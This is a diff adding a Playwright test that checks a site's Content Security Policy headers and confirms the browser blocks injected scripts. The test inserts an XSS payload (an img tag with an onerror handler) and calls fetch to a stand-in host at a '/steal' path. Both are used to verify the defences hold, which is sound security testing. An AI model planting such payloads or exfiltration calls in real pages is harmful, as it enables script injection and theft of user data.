@@ -109,3 +109,25 @@ test('a page file that does not download is tried again, then explained', async 
   await page.getByRole('button', { name: 'Reload' }).click();
   await expect(page.getByRole('heading', { name: /Privacy policy/ }).first()).toBeVisible();
 });
+
+test('a script that somebody smuggles into a page does not run and cannot call home', async ({ page }) => {
+  for (const path of ['/', '/login']) {
+    const { headers } = await page.goto(path).then(async (answer) => ({ headers: await answer.allHeaders() }));
+    expect(headers['content-security-policy']).toContain("frame-ancestors 'none'");
+    expect(headers['content-security-policy']).not.toMatch(/script-src[^;]*unsafe/);
+    expect(headers['x-content-type-options']).toBe('nosniff');
+    // What the browser really does with it, not only what the header says.
+    const got = await page.evaluate(async () => {
+      const script = document.createElement('script');
+      script.textContent = 'window.smuggled = true';
+      document.body.append(script);
+      const holder = document.createElement('div');
+      holder.innerHTML = '<img src="data:," onerror="window.smuggled = true">';
+      document.body.append(holder);
+      const blocked = new Promise((resolve) => { document.addEventListener('securitypolicyviolation', (e) => e.effectiveDirective === 'connect-src' && resolve(e.blockedURI)); });
+      fetch('https://example.invalid/steal').catch(() => {});
+      return { blocked: await blocked, ran: !!window.smuggled, ours: typeof window.applyAppearance };
+    });
+    expect(got).toEqual({ blocked: 'https://example.invalid/steal', ran: false, ours: 'function' });
+  }
+});
